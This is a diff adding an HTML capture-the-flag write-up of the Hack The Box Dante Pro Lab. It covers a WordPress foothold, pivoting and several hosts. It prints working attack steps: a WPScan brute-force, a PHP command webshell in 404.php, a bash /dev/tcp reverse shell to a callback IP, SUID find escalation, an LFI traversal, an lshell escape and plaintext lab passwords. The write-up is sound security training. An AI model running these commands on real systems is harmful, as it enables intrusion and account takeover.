@@ -1,0 +1,733 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Dante (HTB Pro Labs) | Ha1qal</title>
+<meta name="description" content="The whole Dante network, host by host: WordPress foothold, Ligolo pivots, two domains and 27 flags.">
+<meta name="theme-color" content="#0d111c">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://ha1qal.github.io/portfolio/writeups/htb-dante/">
+<meta property="og:type" content="article"><meta property="og:title" content="Dante (HTB Pro Labs) | Ha1qal"><meta property="og:description" content="The whole Dante network, host by host: WordPress foothold, Ligolo pivots, two domains and 27 flags."><meta property="og:image" content="https://ha1qal.github.io/portfolio/assets/og.jpg"><meta property="og:url" content="https://ha1qal.github.io/portfolio/writeups/htb-dante/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="/portfolio/assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="/portfolio/assets/zen-maru-700.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/portfolio/assets/site.2d4c7321.css">
+<link rel="alternate" type="application/rss+xml" title="Ha1qal" href="/portfolio/feed.xml">
+<script src="/portfolio/assets/site.4e677d00.js" defer></script>
+<script type="speculationrules">{"prefetch":[{"where":{"href_matches":"/portfolio/*/"},"eagerness":"moderate"}]}</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><nav aria-label="Main"><a class="brand" href="/portfolio/"><img src="/portfolio/assets/icon.svg" width="26" height="26" alt="">Ha1qal</a><a href="/portfolio/writeups/" aria-current="page">Writeups</a><a href="/portfolio/notes/">Notes</a><a href="/portfolio/about/">About</a></nav></header>
+<main id="main">
+<article class="wide"><header><p class="meta"><a href="/portfolio/writeups/#prolabs">HTB Pro Labs</a></p><h1>Dante</h1><p class="lede">The whole Dante network, host by host: WordPress foothold, Ligolo pivots, two domains and 27 flags.</p><p class="meta">Pentest<i></i><time datetime="2026-10-24">24 Oct 2026</time><i></i>30 min read</p></header>
+<details class="toc"><summary>On this page</summary><nav aria-label="On this page"><ol><li><a href="#1-scope-infrastructure-and-route-topology">1. Scope, infrastructure and route topology</a></li><li><a href="#2-first-foothold-dante-web-nix01">2. First foothold: DANTE-WEB-NIX01</a></li><li><a href="#3-internal-reconnaissance-and-ligolo-pivot">3. Internal reconnaissance and Ligolo pivot</a></li><li><a href="#4-dante-nix02-lfi-restricted-shell-and-overlayfs">4. DANTE-NIX02: LFI, restricted shell and OverlayFS</a></li><li><a href="#5-dante-nix03-smb-pcap-to-webmin-root">5. DANTE-NIX03: SMB PCAP to Webmin root</a></li><li><a href="#6-dante-nix04-blog-sql-injection-and-sudo-bypass">6. DANTE-NIX04: blog SQL injection and sudo bypass</a></li><li><a href="#7-dante-ws01-forum-upload-and-druva-insync">7. DANTE-WS01: forum upload and Druva inSync</a></li><li><a href="#8-dante-ws03-unrestricted-upload-and-godpotato">8. DANTE-WS03: unrestricted upload and GodPotato</a></li><li><a href="#9-dante-dc01-ms17-010-domain-discovery-and-backups">9. DANTE-DC01: MS17-010, domain discovery and backups</a></li><li><a href="#10-dante-ws02-windows-service-misconfiguration">10. DANTE-WS02: Windows service misconfiguration</a></li><li><a href="#11-second-subnet-dante-dc02-and-separate-ad-domain">11. Second subnet: DANTE-DC02 and separate AD domain</a></li><li><a href="#12-dante-admin-nix05-ssh-and-pwnkit">12. DANTE-ADMIN-NIX05: SSH and PwnKit</a></li><li><a href="#13-dante-admin-nix06-hashed-ssh-clue-and-sudo-group">13. DANTE-ADMIN-NIX06: hashed SSH clue and sudo group</a></li><li><a href="#14-dante-sql01-leaked-sql-password-to-system">14. DANTE-SQL01: leaked SQL password to SYSTEM</a></li><li><a href="#15-last-box-dante-nix07--jenkins">15. Last box: DANTE-NIX07 / Jenkins</a></li><li><a href="#16-full-recovered-flag-inventory">16. Full recovered flag inventory</a></li><li><a href="#17-credentials-and-attack-dependencies">17. Credentials and attack dependencies</a></li><li><a href="#18-dead-ends-diagnostics-and-lessons">18. Dead ends, diagnostics and lessons</a></li><li><a href="#19-cleanup-and-remediation">19. Cleanup and remediation</a></li><li><a href="#closing-summary">Closing summary</a></li></ol></nav></details><div class="prose">
+<p><strong>Assessment:</strong> Hack The Box Dante Pro Lab (authorized lab environment)<br><strong>Investigation period:</strong> October 2026<br><strong>Final user-reported result:</strong> <strong>27/27 flags collected</strong><br><strong>Starting point:</strong> Kali Linux → HTB VPN → <code>10.10.110.100</code><br><strong>Last completed machine:</strong> <code>DANTE-NIX07</code>, <code>172.16.1.19</code><br><strong>Note:</strong> flag values are redacted in this public copy.  </p>
+<blockquote>
+<p><strong>Evidence conventions.</strong> <strong>Confirmed</strong> means the particular login, shell, privilege or flag was captured in our lab session or preserved checkpoint. <strong>Reconstructed</strong> means a procedure reflects a demonstrated technique but the original command-by-command transcript is missing; treat snippets as explanatory templates, not verbatim history. <strong>Unresolved</strong> means no adequate contemporaneous evidence survives. This matters because some earlier sessions were reset and because public writeups sometimes gave hints before we independently verified them. The user&#39;s final 27/27 result is accepted as the overall outcome; the surviving notes explicitly identify 26 complete flag strings, plus a 27th flag-shaped <code>robots.txt</code> entry whose individual scoreboard submission wasn&#39;t preserved.</p>
+</blockquote>
+<hr>
+<hr>
+<h2 id="1-scope-infrastructure-and-route-topology"><a href="#1-scope-infrastructure-and-route-topology">1. Scope, infrastructure and route topology</a></h2>
+<p>The engagement began with the HTB VPN and the external Dante host. The firewall endpoint <code>10.10.110.2</code> was specifically <strong>out of scope</strong>; we did not treat it as an attack target. The internal networks were investigated through validated, in-lab pivots.</p>
+<h3 id="11-address-book"><a href="#11-address-book">1.1 Address book</a></h3>
+<div class="table" tabindex="0"><table><thead><tr><th>Host</th><th>IP / interface</th><th>OS / role</th><th>Notable entry point</th></tr></thead><tbody><tr><td>DANTE-WEB-NIX01</td><td><code>10.10.110.100</code>, <code>172.16.1.100</code></td><td>Ubuntu, web/FTP</td><td>WordPress 5.4.1 on TCP65000, anonymous FTP</td></tr><tr><td>DANTE-NIX02</td><td><code>172.16.1.10</code></td><td>Linux</td><td>HTTP LFI, SSH, restricted <code>lshell</code></td></tr><tr><td>DANTE-NIX03</td><td><code>172.16.1.17</code></td><td>Linux</td><td>Anonymous SMB, Webmin 1.900/TCP10000</td></tr><tr><td>DANTE-NIX04</td><td><code>172.16.1.12</code></td><td>Linux</td><td>AppGini blog, SSH, MySQL</td></tr><tr><td>DANTE-WS01</td><td><code>172.16.1.13</code></td><td>Windows</td><td>XAMPP forum <code>/discuss</code></td></tr><tr><td>DANTE-WS02</td><td><code>172.16.1.101</code></td><td>Windows</td><td>FileZilla FTP, SMB, WinRM</td></tr><tr><td>DANTE-WS03</td><td><code>172.16.1.102</code></td><td>Windows</td><td>Marriage registration site / PHP upload</td></tr><tr><td>DANTE-DC01</td><td><code>172.16.1.20</code></td><td>Windows, <code>DANTE.local</code> DC</td><td>SMBv1/MS17-010, later AD access</td></tr><tr><td>DANTE-SQL01</td><td><code>172.16.1.5</code></td><td>Windows Server 2016</td><td>FTP, SMB, MS SQL SQLEXPRESS/1433</td></tr><tr><td>DANTE-NIX07</td><td><code>172.16.1.19</code></td><td>Ubuntu, Jenkins</td><td>Jenkins 2.240 on TCP8080</td></tr><tr><td>DANTE-FW01</td><td><code>172.16.1.1</code></td><td>pfSense gateway</td><td>Route only; not exploited</td></tr><tr><td>DANTE-DC02</td><td><code>172.16.2.5</code></td><td>Windows Server 2019, <code>DANTE.ADMIN</code> DC</td><td>Kerberos, LDAP, SMB, WinRM</td></tr><tr><td>DANTE-ADMIN-NIX05</td><td><code>172.16.2.101</code></td><td>Ubuntu 20.04</td><td>SSH, vulnerable polkit</td></tr><tr><td>DANTE-ADMIN-NIX06</td><td><code>172.16.2.6</code></td><td>Ubuntu 18.04</td><td>SSH, vulnerable polkit / sudo group</td></tr></tbody></table></div>
+<p><strong>Important:</strong> <code>DANTE.local</code> and <code>DANTE.ADMIN</code> were <strong>different Active Directory domains</strong>, with no trust established by our DC01 domain enumeration. A domain credential or local Administrator hash is not automatically portable across hosts.</p>
+<h3 id="12-conceptual-network-graph"><a href="#12-conceptual-network-graph">1.2 Conceptual network graph</a></h3>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Kali Linux -- HTB VPN (tun0)
+   |
+   |  10.10.110.100:21,22,65000
+   v
+DANTE-WEB-NIX01 (www-data -&gt; james -&gt; euid 0)
+   |  ens160/ethX: 172.16.1.100
+   |  Ligolo 'dante' tunnel
+   v
+172.16.1.0/24 (NIX02/03/04, WS01/02/03, SQL01, NIX07, DC01)
+   |
+   +-- DANTE-DC01 (SYSTEM), secondary Ligolo 'dante2'
+   |      |
+   |      v
+   |   172.16.2.5 DANTE-DC02 (jbercov -&gt; domain Administrator)
+   |      |
+   |      +-- Agent launched on DC02, Ligolo 'dante3'
+   |              |
+   |              v
+   |           172.16.2.101 NIX05 (julian -&gt; root)
+   |              |
+   |              v
+   |           172.16.2.6 NIX06 (julian -&gt; plongbottom -&gt; root)
+   |              |
+   |              +--&gt; /home/julian/Desktop/SQL -&gt; SQL01 credential
+   |              +--&gt; DC02 Jenkins.bat -&gt; Jenkins admin credential
+   |
+   +-- SQL01 (sophie -&gt; MSSQL service -&gt; SYSTEM)
+   +-- NIX07 Jenkins (admin console -&gt; jenkins -&gt; ian/disk -&gt; root flag)</code></pre></div>
+<p>The boxes were not necessarily finished in the order of this graph: the investigation revisited earlier hosts to retrieve credentials needed later. The chapters follow first foothold → network pivot → earlier internal machines → administrative subnet → final unresolved targets.</p>
+<h3 id="13-initial-vpn-verification"><a href="#13-initial-vpn-verification">1.3 Initial VPN verification</a></h3>
+<p>The first checkpoint showed Kali on <code>tun0</code> with <code>10.10.15.82/23</code>, reaching <code>10.10.110.0/24</code> through <code>10.10.14.1</code>. On the later October 24 session Kali used <code>10.10.16.53</code>. Always replace callback IPs when a VPN session changes.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ip <span class="hljs-attr">-br</span> addr show tun0
+ip route get 10.10.110.100
+<span class="hljs-built_in">sudo</span> nmap <span class="hljs-attr">-sn</span> <span class="hljs-attr">-n</span> <span class="hljs-attr">-e</span> tun0 <span class="hljs-attr">-PE</span> <span class="hljs-attr">-PS22</span>,80,443,445,3389 \
+  <span class="hljs-attr">-PA80</span>,443 <span class="hljs-attr">--reason</span> <span class="hljs-attr">-oA</span> host-discovery 10.10.110.0/24
+<span class="hljs-built_in">sudo</span> nmap <span class="hljs-attr">-sS</span> <span class="hljs-attr">-p-</span> <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-n</span> <span class="hljs-attr">-T4</span> <span class="hljs-attr">--reason</span> <span class="hljs-attr">--open</span> \
+  <span class="hljs-attr">-oA</span> web-full 10.10.110.100
+<span class="hljs-built_in">sudo</span> nmap <span class="hljs-attr">-sV</span> <span class="hljs-attr">-sC</span> <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-n</span> <span class="hljs-attr">-p</span> 21,22,80,445,65000 \
+  <span class="hljs-attr">-oA</span> web-services 10.10.110.100</code></pre></div>
+<p>Initial externally exposed services: vsftpd 3.0.3 (<code>21</code>), OpenSSH (<code>22</code>), Apache 2.4.41 (<code>65000</code>). Ports 80/445 were filtered at the early scan.</p>
+<hr>
+<h2 id="2-first-foothold-dante-web-nix01"><a href="#2-first-foothold-dante-web-nix01">2. First foothold: DANTE-WEB-NIX01</a></h2>
+<h3 id="21-anonymous-ftp-and-the-critical-to-do-list"><a href="#21-anonymous-ftp-and-the-critical-to-do-list">2.1 Anonymous FTP and the critical to-do list</a></h3>
+<p>FTP anonymous login worked, but passive-mode directory listings stalled: the server advertised an internal passive data address. <strong>Active FTP</strong> resolved it.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-comment"># Historical Kali VPN IP shown; use your live tun0 IP in another session.</span>
+curl <span class="hljs-attr">-v</span> <span class="hljs-attr">--ftp-port</span> 10.10.15.82 <span class="hljs-attr">-u</span> <span class="hljs-string">&#x27;anonymous:anonymous@&#x27;</span> \
+  <span class="hljs-string">&#x27;ftp://10.10.110.100/&#x27;</span>
+curl <span class="hljs-attr">-fsS</span> <span class="hljs-attr">--ftp-port</span> 10.10.15.82 <span class="hljs-attr">-u</span> <span class="hljs-string">&#x27;anonymous:anonymous@&#x27;</span> \
+  <span class="hljs-attr">-o</span> todo.txt <span class="hljs-string">&#x27;ftp://10.10.110.100/Transfer/Incoming/todo.txt&#x27;</span>
+<span class="hljs-built_in">cat</span> todo.txt</code></pre></div>
+<p>Evidence from <code>/Transfer/Incoming/todo.txt</code>:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>- Finalize Wordpress permission changes - PENDING
+- Update links to to utilize DNS Name prior to changing to port 80 - PENDING
+- Remove LFI vuln from the other site - PENDING
+- Reset James' password to something more secure - PENDING
+- Harden the system prior to the Junior Pen Tester assessment - IN PROGRESS</code></pre></div>
+<p>That immediately suggested WordPress, misconfigured site links, an LFI on another internal site, and a likely weak James password.</p>
+<h3 id="22-enumerating-wordpress-behind-a-broken-host-header"><a href="#22-enumerating-wordpress-behind-a-broken-host-header">2.2 Enumerating WordPress behind a broken Host header</a></h3>
+<p>The base Apache page appeared at <code>/</code>, while WordPress was installed at <code>/wordpress/</code>. The application redirected to an unreachable internal address or to the wrong TCP port. Sending the correct <code>Host</code> header fixed access <strong>without connecting to the internal IP directly</strong>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-i</span> <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;Host: 172.16.1.11:65000&#x27;</span> \
+  <span class="hljs-string">&#x27;http://10.10.110.100:65000/wordpress/&#x27;</span>
+
+wpscan <span class="hljs-attr">--url</span> <span class="hljs-string">&#x27;http://10.10.110.100:65000/wordpress/&#x27;</span> \
+  <span class="hljs-attr">--headers</span> <span class="hljs-string">&#x27;Host: 172.16.1.11:65000&#x27;</span> \
+  <span class="hljs-attr">--ignore-main-redirect</span> <span class="hljs-attr">--force</span> \
+  <span class="hljs-attr">--enumerate</span> p,t,u <span class="hljs-attr">--plugins-detection</span> passive</code></pre></div>
+<p>WordPress version <strong>5.4.1</strong> and theme <strong>Twenty Twenty 1.2</strong> were observed. <code>james</code> was confirmed as a real login name by the difference between “unknown user” and “incorrect password” responses.</p>
+<p>A historical WPScan run reported <code>james / Toyota</code>, but an earlier single-candidate run had been a <strong>false positive</strong>. We only treated this credential as real after later interactive browser authentication succeeded. Case mattered: <code>Toyota</code> is not <code>toyota</code>.</p>
+<p>A historical command for the wordlist scan was:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>wpscan <span class="hljs-attr">--url</span> <span class="hljs-string">&#x27;http://10.10.110.100:65000/wordpress/&#x27;</span> \
+  <span class="hljs-attr">--headers</span> <span class="hljs-string">&#x27;Host: 172.16.1.11:65000&#x27;</span> \
+  <span class="hljs-attr">--ignore-main-redirect</span> <span class="hljs-attr">--force</span> \
+  <span class="hljs-attr">-U</span> james <span class="hljs-attr">-P</span> rockyou-resume2.txt \
+  <span class="hljs-attr">--password-attack</span> wp-login <span class="hljs-attr">--max-threads</span> 5 <span class="hljs-attr">--max-retries</span> 1</code></pre></div>
+<h3 id="23-authenticated-theme-editor-to-www-data-command-execution"><a href="#23-authenticated-theme-editor-to-www-data-command-execution">2.3 Authenticated theme editor to <code>www-data</code> command execution</a></h3>
+<p>With James&#39; WordPress administrative session, the built-in theme editor could modify the active theme&#39;s <code>404.php</code>. A guarded PHP handler was placed in that file and tested through a deliberately nonexistent WordPress page. <strong>A 404 HTTP status was expected:</strong> the relevant proof was a marker and the output of <code>id</code> in the response body.</p>
+<p>Illustrative <em>equivalent</em> PHP probe (the original editor payload is not preserved byte-for-byte):</p>
+<div class="code"><div class="bar"><span>php</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;dante_shell&#x27;</span>]) &amp;&amp; <span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;dante_shell&#x27;</span>] === <span class="hljs-string">&#x27;dante-shell-2026&#x27;</span>) {
+    <span class="hljs-keyword">echo</span> <span class="hljs-string">&quot;DANTE_PHP_TEST\n&quot;</span>;
+    <span class="hljs-title function_ invoke__">passthru</span>(<span class="hljs-string">&#x27;id&#x27;</span>);
+}
+<span class="hljs-meta">?&gt;</span></code></pre></div>
+<p>Test:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-sS</span> <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;Host: 172.16.1.11:65000&#x27;</span> \
+  <span class="hljs-string">&#x27;http://10.10.110.100:65000/wordpress/?p=99999999&amp;dante_shell=dante-shell-2026&#x27;</span></code></pre></div>
+<p><strong>Confirmed:</strong> PHP executed under <code>www-data</code>.</p>
+<h3 id="24-reverse-shell-james-account-and-suid-root"><a href="#24-reverse-shell-james-account-and-suid-root">2.4 Reverse shell, James account and SUID root</a></h3>
+<p>A Kali listener was started:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nc <span class="hljs-attr">-lvnp</span> 4444</code></pre></div>
+<p>The PHP handler was changed to launch a reverse Bash connection. The earlier successful run used callback <code>10.10.16.58:4444</code> (the VPN address of that session):</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>bash <span class="hljs-attr">-c</span> <span class="hljs-string">&#x27;bash -i &gt;&amp; /dev/tcp/10.10.16.58/4444 0&gt;&amp;1&#x27;</span></code></pre></div>
+<p>After triggering the WordPress URL, Kali received an interactive callback as <code>www-data</code>. The recovered James password also worked against the Linux account:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>su - james
+<span class="hljs-comment"># Password: Toyota</span>
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">cat</span> /home/james/flag.txt</code></pre></div>
+<p><strong>James flag:</strong> <code>DANTE{REDACTED}</code></p>
+<p>SUID enumeration revealed a root-owned SUID <code>find</code> executable:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>find / <span class="hljs-attr">-xdev</span> <span class="hljs-attr">-type</span> f <span class="hljs-attr">-perm</span> <span class="hljs-attr">-4000</span> 2&gt;/dev/null
+<span class="hljs-built_in">ls</span> <span class="hljs-attr">-l</span> /usr/bin/find
+/usr/bin/find /dev/null <span class="hljs-attr">-exec</span> /bin/bash <span class="hljs-attr">-p</span> \; <span class="hljs-attr">-quit</span>
+<span class="hljs-built_in">id</span>
+<span class="hljs-built_in">cat</span> /root/flag.txt</code></pre></div>
+<p><code>id</code> showed <code>uid=1001(james)</code> with <strong><code>euid=0(root)</code></strong>. This is <strong>effective root</strong>, not a changed real UID.</p>
+<p><strong>Root flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="25-additional-early-flag-shaped-text"><a href="#25-additional-early-flag-shaped-text">2.5 Additional early flag-shaped text</a></h3>
+<p>The Apache <code>robots.txt</code> had a disallow entry containing <code>DANTE{REDACTED}</code>. It was <strong>observed</strong>, but the surviving checkpoint did not establish whether that particular string was submitted and accepted as one of the 27. It is separately tagged in the final inventory; don&#39;t quietly represent it as verified submission evidence.</p>
+<hr>
+<h2 id="3-internal-reconnaissance-and-ligolo-pivot"><a href="#3-internal-reconnaissance-and-ligolo-pivot">3. Internal reconnaissance and Ligolo pivot</a></h2>
+<h3 id="31-network-discovery-from-the-first-compromised-host"><a href="#31-network-discovery-from-the-first-compromised-host">3.1 Network discovery from the first compromised host</a></h3>
+<p><code>DANTE-WEB-NIX01</code> also had <code>172.16.1.100/24</code> and access to the lab internal subnet. Since <code>nmap</code> was absent locally, lightweight ICMP and Python TCP connect tests were used before setting up a proper pivot.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ip <span class="hljs-attr">-br</span> <span class="hljs-attr">-4</span> addr
+ip <span class="hljs-attr">-4</span> route
+<span class="hljs-keyword">for</span> last <span class="hljs-keyword">in</span> 1 5 10 12 13 17 19 20 101 102; <span class="hljs-keyword">do</span>
+  <span class="hljs-built_in">echo</span> <span class="hljs-string">&quot;===== 172.16.1.<span class="hljs-variable">$last</span> =====&quot;</span>
+  ping <span class="hljs-attr">-c</span> 1 <span class="hljs-attr">-W</span> 1 <span class="hljs-string">&quot;172.16.1.<span class="hljs-variable">$last</span>&quot;</span> | grep <span class="hljs-attr">-E</span> <span class="hljs-string">&#x27;bytes from|100% packet loss&#x27;</span>
+<span class="hljs-keyword">done</span></code></pre></div>
+<p>The confirmed open-port sample from the first internal sweep:</p>
+<div class="table" tabindex="0"><table><thead><tr><th>Internal host</th><th>Observed open TCP ports (selected scan)</th></tr></thead><tbody><tr><td><code>.1</code></td><td>80, 443</td></tr><tr><td><code>.5</code></td><td>21,111,135,139,445,1433,5985</td></tr><tr><td><code>.10</code></td><td>22,80,139,445</td></tr><tr><td><code>.12</code></td><td>21,22,80,443,3306</td></tr><tr><td><code>.13</code></td><td>80,443,445</td></tr><tr><td><code>.17</code></td><td>80,139,445; later Webmin 10000</td></tr><tr><td><code>.19</code></td><td>80,8080</td></tr><tr><td><code>.20</code></td><td>22,53,80,88,135,139,389,443,445,464,636,3268,3269,3389,5985,9389</td></tr><tr><td><code>.101</code></td><td>21,135,139,445,5985</td></tr><tr><td><code>.102</code></td><td>80,135,139,443,445,3306,3389,5985</td></tr></tbody></table></div>
+<p>Port absence in a bounded scan is <strong>not</strong> proof the service does not exist.</p>
+<h3 id="32-stable-ssh-foothold-and-ligolo-ng"><a href="#32-stable-ssh-foothold-and-ligolo-ng">3.2 Stable SSH foothold and Ligolo-ng</a></h3>
+<p>After owning James&#39; Linux account, SSH became a stable alternative to keeping a WordPress reverse shell alive:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ssh james@10.10.110.100
+<span class="hljs-comment"># Password: Toyota</span>
+<span class="hljs-comment"># Later validated SSH key: ~/.ssh/dante_lab</span></code></pre></div>
+<p>Ligolo-ng established user-space TCP routing from Kali into the internal network. Historical interface labels:</p>
+<ul>
+<li><code>dante</code>: first pivot through WEB-NIX01 into <code>172.16.1.0/24</code>.</li>
+<li><code>dante2</code>: later through DC01 for the administrative network.</li>
+<li><code>dante3</code>: later through DC02 for hosts reachable from that domain controller.</li>
+</ul>
+<p>Representative Kali setup (match the installed Ligolo version&#39;s CLI, since command syntax changes by release):</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> ip tuntap add user <span class="hljs-string">&quot;<span class="hljs-subst">$(whoami)</span>&quot;</span> mode tun dante
+<span class="hljs-built_in">sudo</span> ip <span class="hljs-built_in">link</span> <span class="hljs-built_in">set</span> dante up
+<span class="hljs-built_in">sudo</span> ip route replace 172.16.1.0/24 dev dante
+./proxy <span class="hljs-attr">-selfcert</span> <span class="hljs-attr">-laddr</span> 0.0.0.0:11601</code></pre></div>
+<p>A Ligolo agent on the compromised host connected back to the proxy. The shell or interactive proxy selected the agent and started the <code>dante</code> tunnel. Afterward Kali could scan only the scoped routed subnet:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ip route get 172.16.1.19
+nmap <span class="hljs-attr">-sT</span> <span class="hljs-attr">-sV</span> <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-n</span> <span class="hljs-attr">-p</span> 22,80,445,1433,5985,8080,10000 172.16.1.19</code></pre></div>
+<p>The actual October 24 agent certificate fingerprint was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>7F3AF4444625BD189208A72428DF5EFB6EED788DA0AEF3B612EF5E3B10CCA6D6</code></pre></div>
+<p>This fingerprint is tied to that Kali proxy instance, not a universal certificate value.</p>
+<hr>
+<h2 id="4-dante-nix02-lfi-restricted-shell-and-overlayfs"><a href="#4-dante-nix02-lfi-restricted-shell-and-overlayfs">4. DANTE-NIX02: LFI, restricted shell and OverlayFS</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.10</code>. <strong>Previously completed:</strong> user + root.</p>
+<h3 id="41-http-lfi-disclosure"><a href="#41-http-lfi-disclosure">4.1 HTTP LFI disclosure</a></h3>
+<p>The earlier checkpoint explicitly records an LFI in <code>/nav.php?page=...</code> which revealed credentials associated with Margaret. The <strong>exact successful traversal string and retrieved file name are not preserved</strong>. A safe reconstruction for testing the file-read behavior would have begun with requests shaped like:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-i</span> <span class="hljs-string">&#x27;http://172.16.1.10/nav.php?page=../../../../etc/passwd&#x27;</span></code></pre></div>
+<p>Do not present that example as a captured successful payload. The subsequent <strong>verified</strong> credential was <code>margaret:Welcome1!2@3#</code>.</p>
+<h3 id="42-ssh-to-restricted-lshell-escape-through-vim"><a href="#42-ssh-to-restricted-lshell-escape-through-vim">4.2 SSH to restricted <code>lshell</code>; escape through Vim</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ssh margaret@172.16.1.10
+<span class="hljs-comment"># Password: Welcome1!2@3#</span></code></pre></div>
+<p>The server restricted commands through <code>lshell</code>, but Vim was available. Inside Vim:</p>
+<div class="code"><div class="bar"><span>vim</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>:<span class="hljs-keyword">set</span> <span class="hljs-keyword">shell</span>=/bin/bash
+:<span class="hljs-keyword">shell</span></code></pre></div>
+<p>This escaped the command whitelist and created a Bash shell. Verification showed <code>uid=1001(margaret)</code>.</p>
+<p><strong>User flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="43-root-through-cve-2023-0386"><a href="#43-root-through-cve-2023-0386">4.3 Root through CVE-2023-0386</a></h3>
+<p>The October 15 checkpoint states that NIX02 had been elevated using <strong>CVE-2023-0386</strong>, the OverlayFS/FUSE copy-up privilege-escalation issue. It recorded root and the second flag but did <strong>not</strong> preserve the exact exploit repository, invocation, or output. Accordingly this is an explanation of the completed route rather than fabricated exact commands.</p>
+<p>Practical checks before applying the chosen PoC were kernel version, OverlayFS and FUSE availability, and mount conditions:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">uname</span> <span class="hljs-attr">-a</span>
+lsmod | grep <span class="hljs-attr">-E</span> <span class="hljs-string">&#x27;overlay|fuse&#x27;</span>
+<span class="hljs-built_in">command</span> <span class="hljs-attr">-v</span> fusermount
+mount | grep overlay
+<span class="hljs-built_in">id</span></code></pre></div>
+<p><strong>Root flag:</strong> <code>DANTE{REDACTED}</code></p>
+<h3 id="44-post-exploitation-artifacts-and-a-separate-possible-hijack-path"><a href="#44-post-exploitation-artifacts-and-a-separate-possible-hijack-path">4.4 Post-exploitation artifacts and a separate possible hijack path</a></h3>
+<p>The later NIX02 reconnection found <code>/home/frank/apache_restart.py</code> importing <code>urllib</code>; <code>/home/frank/urllib/__init__.py</code> contained an attacker-authored reverse-shell callback. This is consistent with <strong>Python import hijacking</strong>, but the available log <strong>does not show</strong> that hijack actually produced the historical root shell. Therefore we don&#39;t substitute it for the checkpoint&#39;s CVE-2023-0386 completion method.</p>
+<p>A Slack archive under Frank&#39;s Downloads also exposed old <code>margaret</code>/<code>frank</code> passwords; these were historical and did not establish current access to other boxes.</p>
+<hr>
+<h2 id="5-dante-nix03-smb-pcap-to-webmin-root"><a href="#5-dante-nix03-smb-pcap-to-webmin-root">5. DANTE-NIX03: SMB PCAP to Webmin root</a></h2>
+<p><strong>Target:</strong> <code>172.16.1.17</code>. <strong>Observed flag count:</strong> one.</p>
+<p>An anonymous SMB share named <code>forensics</code> exposed a packet-capture artifact named <code>monitor</code>. The recorded investigative progression was share listing → capture retrieval → traffic analysis → identifying Webmin credentials → authenticating to Webmin as root.</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>smbclient <span class="hljs-attr">-N</span> <span class="hljs-attr">-L</span> //172.16.1.17
+smbclient <span class="hljs-attr">-N</span> //172.16.1.17/forensics
+<span class="hljs-comment"># Inside smbclient: ls ; get monitor ; exit</span>
+file monitor
+capinfos monitor
+tshark <span class="hljs-attr">-r</span> monitor <span class="hljs-attr">-q</span> <span class="hljs-attr">-z</span> endpoints,ip</code></pre></div>
+<p>The captured authentication material ultimately led to <strong>Webmin</strong> <code>admin:Password6543</code>. The Webmin service responded on <strong>HTTP</strong>, not HTTPS, at:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>http://172.16.1.17:10000/</code></pre></div>
+<p>Headers included <code>Server: MiniServ/1.900</code>. After login, the authenticated administrative command console executed with root privileges; this was confirmed on the actual host.</p>
